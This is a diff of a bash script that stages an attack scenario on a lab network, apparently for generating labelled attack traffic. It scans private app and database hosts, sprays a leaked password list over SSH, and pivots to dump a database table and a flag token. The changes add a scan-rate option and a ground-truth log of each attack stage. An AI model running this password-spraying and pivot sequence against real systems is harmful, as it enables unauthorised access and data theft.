@@ -1,23 +1,31 @@
 #!/bin/bash
 # Reproducible east-west (server-to-server) scenario, launched from the
-# compromised web server.
+# compromised web server against the application and database tiers.
 #   1. discover services on the app and database tiers
-#   2. find the app service-account password by spraying the leaked list
+#   2. crack the service account on app by spraying the leaked password list
 #   3. log into app and read the database records table through it
+# Usage: attack.sh [fast|slow]      (scan rate; default fast)
+RATE=${1:-fast}
 APP=10.2.2.11
 DB=10.2.3.11
 USER=appsvc
 LOOT=$HOME/loot.txt
+TRUTH=$HOME/attack_truth.log
 
-echo "=== [1] discovery ==="
-python3 ~/.local/bin/scan.py $APP $DB
+note(){ echo "$(date +%s) B $1 10.2.1.11 $2" >>"$TRUTH"; }
+
+echo "=== [1] discovery (rate=$RATE) ==="
+note scan "$APP,$DB"
+~/.local/bin/scan.py --rate "$RATE" $APP $DB
 
 echo "=== [2] credential access (password spray on $USER@$APP) ==="
+note spray "$APP"
 PW=$(~/.local/bin/sshspray.sh $USER $APP ~/passwords.txt | awk '/^FOUND/{print $NF}')
-if [ -z "$PW" ]; then echo "spray failed — no password recovered"; exit 1; fi
+if [ -z "$PW" ]; then echo "spray failed - no password recovered (host may be isolated)"; exit 1; fi
 echo "recovered password: $PW"
 
 echo "=== [3] pivot: read the database through app ==="
+note pivot "$DB"
 rm -f "$LOOT"
 EXP=$(mktemp)
 cat > "$EXP" <<EXPECT
@@ -29,8 +37,14 @@ expect {
     eof
 }
 EXPECT
-expect -f "$EXP"
-rm -f "$EXP"
+expect -f "$EXP"; rm -f "$EXP"
+
+TOKEN=$(grep -oE 'DBFLAG=[0-9a-fA-F]+' "$LOOT" | head -1 | cut -d= -f2)
 echo
-echo "=== done; database table staged at $LOOT on web ==="
-grep -q FLAG "$LOOT" && echo "exfiltration confirmed (FLAG present in loot.txt)"
+if [ -n "$TOKEN" ]; then
+    echo "=== done; database table staged at $LOOT on web ==="
+    echo "RESULT db_token=$TOKEN"
+else
+    echo "pivot failed - no token recovered (host may be isolated)"
+    exit 1
+fi
